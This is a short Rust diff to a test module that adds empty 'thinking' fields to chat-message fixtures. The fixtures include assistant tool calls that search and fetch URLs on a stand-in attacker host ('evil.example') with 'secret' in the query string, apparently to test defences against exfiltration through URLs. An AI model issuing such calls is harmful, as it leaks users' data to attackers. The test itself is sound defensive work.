@@ -565,6 +565,7 @@ mod tests {
                 content: "Summarise https://Example.com/post#intro please".into(),
                 images: vec![],
                 tool_calls: vec![],
+                thinking: None,
             },
             ChatMessageIn {
                 role: "assistant".into(),
@@ -574,6 +575,7 @@ mod tests {
                     call(SEARCH_TOOL, report("x https://evil.example/?q=secret", &[])),
                     call(FETCH_TOOL, "Couldn't read x https://evil.example/?u=secret: Invalid URL".into()),
                 ],
+                thinking: None,
             },
         ];
         remember_request(chat, &messages);
